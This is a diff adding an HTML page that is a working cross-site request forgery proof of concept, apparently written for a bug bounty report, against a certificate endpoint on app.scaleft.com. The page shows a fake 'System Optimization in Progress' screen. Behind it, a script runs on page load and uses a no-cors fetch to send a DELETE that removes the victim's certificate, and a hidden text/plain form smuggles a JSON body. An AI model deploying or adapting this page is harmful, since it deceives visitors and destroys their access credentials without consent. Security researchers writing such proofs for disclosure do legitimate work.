@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<body>
+  <h1>System Optimization in Progress...</h1>
+  <p>Please do not close this window.</p>
+
+  <form id="attack-form" 
+        action="https://app.scaleft.com/v1/teams/bugcrowd-sudo/certificates/033f4ac9-2444-47e3-8bbd-8fc6f8b0342f" 
+        method="POST" 
+        enctype="text/plain">
+    
+    <input type="hidden" name='{"unused":"' value='"}'>
+  </form>
+
+      
+  <script>
+    // Using Fetch with text/plain to send an actual DELETE verb
+    // This is the most reliable way if the server strictly requires the DELETE method.
+    fetch("https://app.scaleft.com/v1/teams/bugcrowd-sudo/certificates/033f4ac9-2444-47e3-8bbd-8fc6f8b0342f", {
+      method: "DELETE",
+      mode: "no-cors", // This prevents the Preflight!
+      headers: {
+        "Content-Type": "text/plain"
+      }
+    }).then(() => {
+      console.log("Exploit sent. Certificate deleted.");
+    });
+  </script>
+</body>
+</html>
